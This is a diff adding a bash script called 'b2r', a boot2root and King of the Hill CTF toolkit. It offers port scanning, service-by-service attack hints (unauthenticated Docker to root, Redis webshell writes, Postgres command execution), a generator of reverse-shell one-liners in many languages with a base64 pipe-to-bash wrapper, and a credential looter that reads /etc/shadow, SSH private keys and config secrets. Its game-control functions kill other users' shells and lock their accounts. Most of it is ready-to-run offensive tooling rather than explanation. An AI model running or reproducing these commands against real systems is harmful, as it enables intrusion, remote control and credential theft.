@@ -1,0 +1,369 @@
+#!/usr/bin/env bash
+# b2r — boot2root + King of the Hill toolkit
+# Single-file bash. Zero deps beyond coreutils (+nmap/wordlists if present).
+# No AI, no external services — pure speed for CTF/KoTH/b2r boxes.
+set -u
+VERSION="2.0.0"
+KING="${B2R_KING:-/root/king.txt}"
+NAME="${B2R_NAME:-}"
+STATE_DIR="${B2R_STATE:-/tmp/.b2r}"
+INTERVAL="${B2R_INTERVAL:-1}"
+
+die()  { printf '\033[31m[x]\033[0m %s\n' "$*" >&2; exit 1; }
+info() { printf '\033[32m[+]\033[0m %s\n' "$*"; }
+warn() { printf '\033[33m[!]\033[0m %s\n' "$*"; }
+hdr()  { printf '\033[36m=== %s ===\033[0m\n' "$*"; }
+need_name() { [ -n "$NAME" ] || die "name required: B2R_NAME=you b2r $CMD  or  b2r $CMD <name>"; }
+is_root() { [ "$(id -u)" = 0 ]; }
+have()  { command -v "$1" >/dev/null 2>&1; }
+
+# ============================================================ BOOT2ROOT
+# ---------------------------------------------------------- scan
+# Port scan: nmap if installed, otherwise raw /dev/tcp sweep of common ports.
+cmd_scan() {
+    local t="${1:-}"
+    [ -n "$t" ] || die "usage: b2r scan <target> [quick|full]"
+    local mode="${2:-quick}"
+    if have nmap; then
+        local syn="-sT"; is_root && syn="-sS"
+        if [ "$mode" = full ]; then
+            info "nmap full TCP + top UDP"
+            nmap $syn -T4 --top-ports 5000 --open -oN "$STATE_DIR/nmap-full.txt" "$t"
+            is_root && nmap -sU --top-ports 50 -T4 --open -oN "$STATE_DIR/nmap-udp.txt" "$t" || warn "UDP scan needs root"
+        else
+            nmap $syn -T4 --top-ports 1000 --open -oN "$STATE_DIR/nmap.txt" "$t"
+            warn "run 'b2r scan $t full' on anything found, then 'b2r enum $t'"
+        fi
+        return
+    fi
+    warn "no nmap — bash TCP connect scan (top ports)"
+    local ports="21 22 23 25 53 80 88 110 111 135 139 143 161 389 443 445 465 587 873 993 995 1080 1194 1433 1521 2049 2181 2375 3000 3128 3306 3389 3690 4369 5000 5432 5601 5900 5985 5986 6379 7001 8000 8008 8009 8080 8081 8086 8088 8443 8888 9000 9001 9042 9090 9092 9200 9300 9418 9999 11211 27017 27018 50000"
+    local open=""
+    for p in $ports; do
+        (timeout 1 bash -c "echo >/dev/tcp/$t/$p") 2>/dev/null && { echo "$p open"; open="$open $p"; } &
+    done
+    wait
+    [ -n "$open" ] && info "open:$open — run 'b2r enum $t'"
+}
+
+# ---------------------------------------------------------- enum
+# Per-service fingerprinting + "what to try first" hints.
+cmd_enum() {
+    local t="${1:-}"
+    [ -n "$t" ] || die "usage: b2r enum <target>"
+    local open=""
+
+    # gather open ports (reuse scan results or quick probe)
+    if have nmap; then
+        info "service detection..."
+        nmap -sV -T4 --open -oN "$STATE_DIR/nmap-sv.txt" "$t" | tee /dev/stderr | \
+            grep -E '^[0-9]+/tcp' | awk '{print $1}' | cut -d/ -f1 > "$STATE_DIR/ports"
+        open=$(cat "$STATE_DIR/ports" 2>/dev/null)
+    else
+        for p in 21 22 23 25 53 80 111 139 143 443 445 873 2049 3306 3389 5432 5900 5985 5986 6379 8000 8080 8443 8888 9000 9200 11211 27017; do
+            (timeout 1 bash -c "echo >/dev/tcp/$t/$p") 2>/dev/null && open="$open $p"
+        done
+    fi
+    [ -z "$open" ] && die "nothing open on $t (try 'b2r scan $t full' — UDP?)"
+    info "open ports:$open"
+
+    for p in $open; do
+        echo
+        case "$p" in
+        21)  hdr "21/ftp";  warn "try: anonymous login, 'ftp $t' user=anonymous pass=anonymous ; ls -la, GET everything; writable dir? upload .php"
+             timeout 5 bash -c "exec 3<>/dev/tcp/$t/21; head -1 <&3" 2>/dev/null;;
+        22)  hdr "22/ssh";  timeout 5 bash -c "exec 3<>/dev/tcp/$t/22; head -1 <&3" 2>/dev/null
+             warn "try: creds from other services, weak user=password, id_rsa looted from web/nfs/smb";;
+        23)  hdr "23/telnet"; warn "banner grab: nc -nv $t 23; try root/root admin/admin";;
+        25)  hdr "25/smtp";  warn "try: VRFY/EXPN user enum; swaks spoofing";;
+        53)  hdr "53/dns";   warn "try: dig axfr @$t DOMAIN  (zone transfer), dig @$t version.bind txt chaos";;
+        80|81|3000|5000|5601|8000|8008|8080|8081|8088|8443|8888|9000|9001|9090|9999)
+             hdr "$p/http"
+             local proto=http; [ "$p" = 8443 ] && proto=https
+             timeout 5 bash -c "printf 'HEAD / HTTP/1.0\r\n\r\n' >&3; cat <&3" 3<>"/dev/tcp/$t/$p" 2>/dev/null | head -6
+             warn "next: b2r web $proto://$t:$p/  ; check /robots.txt /sitemap.xml /server-status; nikto/dirsearch if installed";;
+        88)  hdr "88/kerberos"; warn "kerbrute userenum; AS-REP roast: GetNPUsers.py";;
+        111) hdr "111/rpcbind"; warn "showmount -e $t  → nfs mounts";;
+        139|445) hdr "$p/smb"
+             warn "try: smbclient -N -L //$t/  ; smbmap -H $t ; enum4linux -a $t ; null session shares + writable";;
+        143) hdr "143/imap"; warn "creds reuse from leaks/popups";;
+        161) hdr "161/snmp"; warn "snmpwalk -c public -v2c $t ; try private/community lists";;
+        389|636) hdr "$p/ldap"; warn "ldapsearch -x -H ldap://$t -b 'dc=...,dc=...' anonymous bind";;
+        873) hdr "873/rsync"; warn "rsync --list-only rsync://$t/ ; module with no auth → up/down files";;
+        1080) hdr "1080/socks"; warn "proxy scan into internal net";;
+        1521) hdr "1521/oracle"; warn "sid enum: odat / tnscmd";;
+        2049) hdr "2049/nfs"; warn "showmount -e $t ; mount -o nolock $t:/share /mnt ; no_root_squash = instant root (make suid bash)";;
+        2181) hdr "2181/zk"; warn "echo srvr | nc $t 2181";;
+        2375) hdr "2375/docker"; warn "UNAUTH DOCKER API: docker -H tcp://$t:2375 run -v /:/mnt alpine chroot /mnt  = instant root";;
+        3306) hdr "3306/mysql"; warn "mysql -h $t -u root (no pass), mysql -h $t -u root -proot; UDF privesc if FILE priv";;
+        3389) hdr "3389/rdp"; warn "xfreerdp; BlueKeep on old boxes";;
+        4369) hdr "4369/epmd"; warn "erlang cookie brute → rabbitmq/node takeover";;
+        5432) hdr "5432/pgsql"; warn "psql -h $t -U postgres; COPY FROM PROGRAM = RCE";;
+        5900) hdr "5900/vnc"; warn "vncviewer $t ; no auth? crack with hydra vnc";;
+        5985|5986) hdr "$p/winrm"; warn "evil-winrm -i $t -u user -p pass";;
+        6379) hdr "6379/redis"; warn "redis-cli -h $t → CONFIG SET dir /var/www/html + SET webshell + SAVE; or write ssh key to /root/.ssh";;
+        9200|9300) hdr "$p/elastic"; warn "curl $t:$p/_cat/indices ; old versions = CVE-2014-3120/2015-1427 RCE";;
+        9418) hdr "9418/git"; warn "git-daemon: git clone git://$t/ — loot source for creds";;
+        11211) hdr "11211/memcached"; warn "echo 'stats items' | nc $t 11211 — session/token loot";;
+        27017|27018) hdr "$p/mongo"; warn "mongosh --host $t ; no auth common; or NoSQLi on the webapp";;
+        50000) hdr "50000/sap?db2?"; warn "fingerprint manually: nc -nv $t 50000";;
+        *)   hdr "$p/unknown"; warn "banner: nc -nv $t $p ; searchsploit <banner>";;
+        esac
+    done
+    echo
+    info "enum done — deep-dive each service, or 'b2r creds' after first shell"
+}
+
+# ---------------------------------------------------------- web
+# Embedded micro-wordlist dirbust + standard recon files.
+cmd_web() {
+    local url="${1%/}"
+    [ -n "$url" ] || die "usage: b2r web <url>   e.g. b2r web http://10.10.10.5/"
+    have curl || warn "no curl — results limited"
+    hdr "headers"
+    curl -ksI --max-time 8 "$url" 2>/dev/null | head -10
+    hdr "standard files"
+    for f in robots.txt sitemap.xml .git/HEAD .svn/entries .env .well-known/security.txt server-status phpinfo.php info.php; do
+        code=$(curl -ks -o /dev/null -w '%{http_code} %{size_download}' --max-time 6 "$url/$f" 2>/dev/null)
+        case "$code" in 200\ *|301\ *|302\ *|401\ *|403\ *) printf '  /%-28s %s\n' "$f" "$code";; esac
+    done
+    hdr "dirbust (built-in top list)"
+    local words="admin administrator login wp-login.php wp-admin dashboard panel api api/v1 swagger graphql backup backups old test dev staging config config.php database db dump.sql phpmyadmin pma console shell cmd upload uploads files static assets js css img images vendor node_modules .git .svn cgi-bin manager html status health metrics actuators actuator server-info debug trace jolokia jenkins script gitlab .well-known user users accounts mail portal intranet private secret hidden temp tmp misc include includes inc lib vendor composer.json package.json Dockerfile docker-compose.yml Makefile README.md CHANGELOG.txt"
+    local hits=0
+    for w in $words; do
+        code=$(curl -ks -o /dev/null -w '%{http_code}' --max-time 4 "$url/$w" 2>/dev/null)
+        case "$code" in 200|301|302|401|403)
+            printf '  /%-28s %s\n' "$w" "$code"; hits=$((hits+1));; esac
+    done
+    info "$hits hits — inspect manually; for real wordlists use dirsearch/gobuster/ffuf"
+}
+
+# ---------------------------------------------------------- rev
+# Reverse shell cheat generator.
+cmd_rev() {
+    local lh="${1:-${B2R_LHOST:-}}"; local lp="${2:-4444}"
+    [ -n "$lh" ] || die "usage: b2r rev <lhost> [lport]  (or B2R_LHOST=ip)"
+    local tun
+    tun=$(ip -4 addr show 2>/dev/null | awk '/inet /{print $2}' | cut -d/ -f1 | grep -v '^127\.' | head -1)
+    [ "$lh" = "me" ] && lh="$tun"
+    hdr "reverse shells → $lh:$lp   (listener: b2r listen $lp)"
+    cat <<EOF
+bash:    bash -i >& /dev/tcp/$lh/$lp 0>&1
+sh:      rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $lh $lp >/tmp/f
+nc -e:   nc -e /bin/sh $lh $lp
+python3: python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("$lh",$lp));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call(["/bin/sh","-i"])'
+python2: python -c 'import socket,subprocess,os;s=socket.socket();s.connect(("$lh",$lp));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call(["/bin/sh","-i"])'
+perl:    perl -e 'use Socket;\$i="$lh";\$p=$lp;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in(\$p,inet_aton(\$i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
+php:     php -r '\$s=fsockopen("$lh",$lp);exec("/bin/sh -i <&3 >&3 2>&3");'
+phpfile: <?php exec("/bin/bash -c 'bash -i >& /dev/tcp/$lh/$lp 0>&1'"); ?>
+ruby:    ruby -rsocket -e 'exit if fork;c=TCPSocket.new("$lh",$lp);while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'
+socat:   socat TCP:$lh:$lp EXEC:/bin/sh,pty,stderr
+powershell: powershell -nop -c "\$c=New-Object System.Net.Sockets.TCPClient('$lh',$lp);...
+EOF
+    warn "base64 wrapper for messy quoting: echo 'bash -i >& /dev/tcp/$lh/$lp 0>&1' | base64 -w0"
+    echo -n "  => "; echo -n "bash -i >& /dev/tcp/$lh/$lp 0>&1" | base64 -w0; echo "  (echo 'B64' | base64 -d | bash)"
+}
+
+# ---------------------------------------------------------- listen
+cmd_listen() {
+    local lp="${1:-4444}"
+    info "listener on :$lp — after connect, upgrade tty: b2r tty"
+    if have rlwrap; then rlwrap nc -lvnp "$lp"
+    elif have nc; then nc -lvnp "$lp"
+    else python3 -c "import socket;s=socket.socket();s.bind(('', $lp));s.listen(1);c,_=s.accept();import os;os.dup2(c.fileno(),0);os.dup2(c.fileno(),1);os.dup2(c.fileno(),2);os.execvp('/bin/bash',['/bin/bash'])"; fi
+}
+
+cmd_tty() {
+    cat <<'EOF'
+=== tty upgrade ===
+python3 -c 'import pty;pty.spawn("/bin/bash")'   (or python, script -qc /bin/bash /dev/null)
+Ctrl-Z →  stty raw -echo; fg  →  Enter Enter
+export TERM=xterm; stty rows 50 cols 200
+EOF
+}
+
+# ---------------------------------------------------------- creds
+# Loot credentials once you have any shell.
+cmd_creds() {
+    hdr "files with possible creds"
+    for f in /etc/passwd /etc/shadow /etc/group /var/www/*/config*.php /var/www/*/wp-config.php /var/www/html/*.php /opt/*/config* /etc/mysql/debian.cnf /root/.bash_history /home/*/.bash_history /home/*/.ssh/id_rsa /root/.ssh/id_rsa /etc/ssh/sshd_config; do
+        for g in $f; do [ -r "$g" ] && echo "--- $g" && head -40 "$g" 2>/dev/null; done
+    done
+    hdr "grep creds in common spots"
+    grep -rInE 'passw|passwd|pwd|secret|token|api[_-]?key' /var/www /opt /srv /etc 2>/dev/null | grep -vE 'Binary|\.min\.js' | head -40
+    hdr "db dumps / archives in home dirs"
+    find /home /root /var/www /opt /srv /tmp -xdev -type f \( -name '*.sql' -o -name '*.db' -o -name '*.sqlite*' -o -name '*.bak' -o -name '*.zip' -o -name '*.tar*' -o -name '*id_rsa*' -o -name '*.kdbx' \) 2>/dev/null | head -30
+}
+
+# ---------------------------------------------------------- privesc
+# Local enumeration — the "I have a shell, get me root" checklist.
+cmd_privesc() {
+    hdr "identity"; id; sudo -l 2>/dev/null | head -20
+    hdr "os"; cat /etc/os-release 2>/dev/null | head -3; uname -a
+    hdr "suid (non-standard)"
+    find / -xdev -perm -4000 -type f 2>/dev/null | grep -vE '^/(usr/)?(bin|sbin)/(su|sudo|passwd|mount|umount|ping|chsh|chfn|newgrp|gpasswd|ssh-agent|pkexec|polkit-agent-helper-1|unix_chkpwd|pt_chown|dbus-daemon-launch-helper|Xorg|snap-confine|login|crontab|at|chage|expiry|fusermount3?|ntfs-3g|ksu|staprun|tcpdump|wireshark|userhelper|squid|pam_timestamp_check|sudoedit|wall|write|screen|mtr|traceroute)$' | head -30
+    hdr "capabilities"; getcap -r / 2>/dev/null | head -15
+    hdr "writable by others (etc/init/scripts)"; find /etc /opt /srv /var/www -writable -type f 2>/dev/null | head -20
+    hdr "cron"; cat /etc/crontab 2>/dev/null | grep -vE '^#|^$'; ls -la /etc/cron.d /var/spool/cron 2>/dev/null | head -15
+    hdr "interesting dirs/files"; find / -xdev -type f \( -name '*.sh' -o -name '*.pl' -o -name '*.py' \) -writable 2>/dev/null | grep -vE '^/(usr|proc|sys)' | head -20
+    hdr "docker/lxd groups"; groups; ls -la /var/run/docker.sock /run/docker.sock 2>/dev/null
+    hdr "nfs no_root_squash"; cat /etc/exports 2>/dev/null
+    hdr "writable PATH dirs"; echo "$PATH" | tr ':' '\n' | while read -r d; do [ -w "$d" ] && echo "WRITABLE: $d"; done
+    hdr "kernel sploits quick-check"
+    uname -r | grep -qE '^2\.[46]\.' && warn "ancient kernel — dirtycow/mempodipper era"
+    warn "auto: getcap + SUID → gtfobins.github.io | sudo -l → anything = instant root usually"
+}
+
+# ============================================================ KOTH
+cmd_grab() {
+    need_name
+    info "grabbing crown as '$NAME' every ${INTERVAL}s — ctrl-c to stop"
+    while :; do printf '%s\n' "$NAME" > "$KING" 2>/dev/null; sleep "$INTERVAL"; done
+}
+cmd_grabd() {
+    need_name; is_root || warn "not root — writes to $KING may fail"
+    mkdir -p "$STATE_DIR"
+    [ -f "$STATE_DIR/grab.pid" ] && kill -0 "$(cat "$STATE_DIR/grab.pid")" 2>/dev/null && die "already running"
+    B2R_NAME="$NAME" B2R_KING="$KING" B2R_INTERVAL="$INTERVAL" setsid nohup "$0" grab >/dev/null 2>&1 &
+    echo $! > "$STATE_DIR/grab.pid"; info "crown loop detached (pid $!)"
+}
+cmd_stop() {
+    [ -f "$STATE_DIR/grab.pid" ] && { kill "$(cat "$STATE_DIR/grab.pid")" 2>/dev/null && info "crown loop stopped"; rm -f "$STATE_DIR/grab.pid"; }
+    [ -f "$STATE_DIR/parry.pid" ] && { kill "$(cat "$STATE_DIR/parry.pid")" 2>/dev/null && info "parry stopped"; rm -f "$STATE_DIR/parry.pid"; }
+}
+cmd_recon() {
+    hdr "who"; w 2>/dev/null | head -8
+    hdr "uid0 accounts"; awk -F: '$3==0' /etc/passwd
+    hdr "king"; ls -la "$KING" 2>/dev/null; cat "$KING" 2>/dev/null
+    hdr "listeners"; (ss -tlnp 2>/dev/null || netstat -tlnp 2>/dev/null) | head -20
+    hdr "ssh keys"; for d in /root/.ssh /home/*/.ssh; do [ -d "$d" ] && ls -la "$d" 2>/dev/null; done
+    hdr "SUID (non-standard)"
+    find / -xdev -perm -4000 -type f 2>/dev/null | grep -vE '^/(usr/)?(bin|sbin)/(su|sudo|passwd|mount|umount|ping|chsh|chfn|newgrp|gpasswd|ssh-agent|pkexec|polkit-agent-helper-1|unix_chkpwd|pt_chown|dbus-daemon-launch-helper|Xorg|snap-confine|login|crontab|at|chage|expiry|fusermount3?|ntfs-3g|ksu|staprun|tcpdump|wireshark|userhelper|squid|pam_timestamp_check|sudoedit|wall|write|screen|mtr|traceroute)$' | head -30
+    hdr "caps"; getcap -r / 2>/dev/null | head -10
+    hdr "docker.sock"; ls -la /var/run/docker.sock /run/docker.sock 2>/dev/null
+    hdr "crons"; cat /etc/crontab 2>/dev/null | grep -vE '^#|^$' | head -10; ls /var/spool/cron 2>/dev/null
+    hdr "suspicious procs"; ps aux 2>/dev/null | grep -iE 'nc |ncat|socat|bash -i|sh -i|/dev/tcp|python[0-9]? .*reverse|miner' | grep -v grep | head -10
+    warn "GTFOBins: any SUID above → gtfobins.github.io = one command to root"
+}
+cmd_harden() {
+    is_root || die "harden needs root"; need_name
+    local me="${SUDO_USER:-$(logname 2>/dev/null || echo root)}"
+    info "hardening — preserving: root + $me"
+    mkdir -p "$STATE_DIR/evicted"
+    for kd in /home/*/.ssh; do
+        u="${kd%/.*}"; u="${u#/home/}"; [ "$u" = "$me" ] && continue
+        [ -f "$kd/authorized_keys" ] && mv "$kd/authorized_keys" "$STATE_DIR/evicted/$u.keys" 2>/dev/null && info "evicted keys: $u"
+    done
+    while IFS=: read -r u _ uid _ _ _ sh; do
+        case "$u" in root|"$me"|sync|shutdown|halt|operator) continue;; esac
+        [ "$uid" -ge 1000 ] || case "$sh" in */sh|*/bash) ;; *) continue;; esac
+        usermod -L "$u" 2>/dev/null
+    done < /etc/passwd
+    info "other passwords locked"
+    local hitlist="gdb python python2 python3 perl ruby nc ncat netcat socat php node lua vim nvim less more find awk gawk busybox docker env expect ftp jq xxd od tee strace ltrace tar zip unzip cp mv chmod chown dash zsh curl wget openssl base64 ssh-keygen"
+    local n=0
+    for pat in $hitlist; do for f in /usr/bin/$pat /bin/$pat /usr/local/bin/$pat /usr/sbin/$pat; do
+        [ -u "$f" ] && chmod u-s "$f" 2>/dev/null && n=$((n+1)); done; done
+    info "stripped SUID from $n binaries"
+    for sock in /var/run/docker.sock /run/docker.sock; do [ -e "$sock" ] && chmod 600 "$sock" && info "locked $sock"; done
+    local k=0
+    for pid in $(ps -eo pid,user,comm 2>/dev/null | awk '$3~/^(bash|sh|dash|zsh|python[0-9.]*|nc|ncat|socat|perl|ruby)$/{print $1":"$2}'); do
+        p="${pid%%:*}"; u="${pid##*:}"; { [ "$u" = root ] || [ "$u" = "$me" ]; } && continue; [ "$p" = $$ ] && continue
+        kill -9 "$p" 2>/dev/null && k=$((k+1))
+    done
+    info "killed $k foreign shells"
+    if have chattr && [ -f "$KING" ]; then
+        printf '%s\n' "$NAME" > "$KING" 2>/dev/null
+        chattr +i "$KING" 2>/dev/null && info "king.txt immutable" || warn "chattr +i failed"
+    fi
+    for c in /var/spool/cron/* /var/spool/cron/crontabs/*; do
+        [ -f "$c" ] || continue; u="${c##*/}"; { [ "$u" = root ] || [ "$u" = "$me" ]; } && continue
+        mv "$c" "$STATE_DIR/evicted/cron-$u" 2>/dev/null && info "evicted crontab: $u"
+    done
+    info "done — 'b2r grabd $NAME' then 'b2r parryd $NAME'"
+}
+cmd_unim() { chattr -i "$KING" 2>/dev/null && info "mutable again" || warn "nothing"; }
+cmd_parry() {
+    is_root || die "parry needs root"; need_name; mkdir -p "$STATE_DIR"
+    snap() { {
+        awk -F: '{print $1":"$3":"$6}' /etc/passwd 2>/dev/null | sort; echo ---keys
+        for d in /root/.ssh /home/*/.ssh; do [ -f "$d/authorized_keys" ] && md5sum "$d/authorized_keys" 2>/dev/null; done
+        echo ---crons; cat /etc/crontab /etc/cron.d/* /var/spool/cron/* /var/spool/cron/crontabs/* 2>/dev/null | md5sum
+        echo ---suid; find / -xdev -perm -4000 -type f 2>/dev/null | sort | md5sum; } ; }
+    [ -f "$STATE_DIR/baseline" ] || { snap > "$STATE_DIR/baseline"; info "baseline saved"; }
+    info "parry watching every ${INTERVAL}s"
+    while :; do
+        snap > "$STATE_DIR/now"
+        if ! cmp -s "$STATE_DIR/baseline" "$STATE_DIR/now"; then
+            warn "$(date +%H:%M:%S) persistence change — countering"
+            while IFS=: read -r u _ uid _; do
+                [ "$uid" = 0 ] && [ "$u" != root ] && { warn "rogue uid0: $u"; usermod -L "$u"; usermod -s /usr/sbin/nologin "$u"; }
+            done < /etc/passwd
+            for kd in /home/*/.ssh; do [ -f "$kd/authorized_keys" ] && {
+                cur=$(md5sum "$kd/authorized_keys" | awk '{print $1}')
+                grep -q "$cur" "$STATE_DIR/baseline" || { warn "foreign keys: $kd"; rm -f "$kd/authorized_keys"; }; }; done
+            find / -xdev -perm -4000 -type f 2>/dev/null | while read -r f; do
+                grep -qxF "$f" "$STATE_DIR/suid-baseline" 2>/dev/null || { case "$f" in */su|*/sudo) continue;; esac; chmod u-s "$f" && warn "stripped SUID: $f"; }
+            done
+            [ -f "$KING" ] && ! grep -qxF "$NAME" "$KING" && { chattr -i "$KING"; printf '%s\n' "$NAME" > "$KING"; chattr +i "$KING"; warn "crown rewritten"; }
+            snap > "$STATE_DIR/baseline"
+        fi
+        sleep "$INTERVAL"
+    done
+}
+cmd_parryd() {
+    need_name; mkdir -p "$STATE_DIR"
+    find / -xdev -perm -4000 -type f 2>/dev/null | sort > "$STATE_DIR/suid-baseline"
+    B2R_NAME="$NAME" B2R_KING="$KING" B2R_INTERVAL="$INTERVAL" setsid nohup "$0" parry >"$STATE_DIR/parry.log" 2>&1 &
+    echo $! > "$STATE_DIR/parry.pid"; info "parry detached (pid $!)"
+}
+cmd_status() {
+    echo "king:  $(cat "$KING" 2>/dev/null || echo '<unreadable>')"
+    echo "grab:  $([ -f "$STATE_DIR/grab.pid" ] && kill -0 "$(cat "$STATE_DIR/grab.pid" 2>/dev/null)" 2>/dev/null && echo running || echo stopped)"
+    echo "parry: $([ -f "$STATE_DIR/parry.pid" ] && kill -0 "$(cat "$STATE_DIR/parry.pid" 2>/dev/null)" 2>/dev/null && echo running || echo stopped)"
+    echo "who:   $(who 2>/dev/null | awk '{print $1}' | sort -u | tr '\n' ' ')"
+}
+cmd_install() { cp "$0" /usr/local/bin/b2r && chmod +x /usr/local/bin/b2r && info "installed /usr/local/bin/b2r" || die "need root"; }
+
+usage() { cat <<EOF
+b2r v$VERSION — boot2root + King of the Hill toolkit (no AI, no deps)
+
+ATTACK (boot2root):
+  scan <target> [full]      port scan (nmap or bash /dev/tcp)
+  enum <target>             per-service fingerprint + first-try hints
+  web <url>                 headers, std files, built-in dirbust
+  rev <lhost> [port]        reverse shell one-liners (all langs, b64 wrapper)
+  listen [port]             nc listener (rlwrap auto) + tty hint
+  tty                       tty upgrade cheat sheet
+  privesc                   local privesc enum (sudo -l, SUID, caps, crons, PATH)
+  creds                     loot creds (configs, history, keys, dbs)
+
+KOTH (crown):
+  recon                     10s box layout: privesc, adversaries, listeners
+  grab  <name>              crown loop foreground
+  grabd <name>              crown loop detached (survives logout)
+  harden <name>             evict keys/shells, strip SUID, lock passwords
+  parry <name>              anti-backdoor watch (auto-revert persistence)
+  parryd <name>             same, detached
+  status / stop / unim      crown state / stop loops / chattr -i
+  install                   → /usr/local/bin/b2r
+
+env: B2R_NAME B2R_KING B2R_INTERVAL B2R_LHOST
+b2r flow:  scan → enum → web → rev → listen → privesc → creds → root
+koth flow: recon → root → harden you → grabd you → parryd you
+EOF
+}
+
+CMD="${1:-}"; shift 2>/dev/null || true
+[ $# -gt 0 ] && [ -z "$NAME" ] && case "$CMD" in grab|grabd|harden|parry|parryd) NAME="$1"; shift;; esac
+case "$CMD" in
+    scan) cmd_scan "$@";;   enum) cmd_enum "$@";;   web) cmd_web "$@";;
+    rev) cmd_rev "$@";;     listen) cmd_listen "$@";; tty) cmd_tty;;
+    privesc) cmd_privesc;;  creds) cmd_creds;;
+    recon) cmd_recon;;      grab) cmd_grab;;        grabd) cmd_grabd;;
+    harden) cmd_harden;;    parry) cmd_parry;;      parryd) cmd_parryd;;
+    status) cmd_status;;    stop) cmd_stop;;        unim) cmd_unim;;
+    install) cmd_install;;
+    ""|-h|--help|help) usage;;
+    *) die "unknown '$CMD' — b2r help";;
+esac
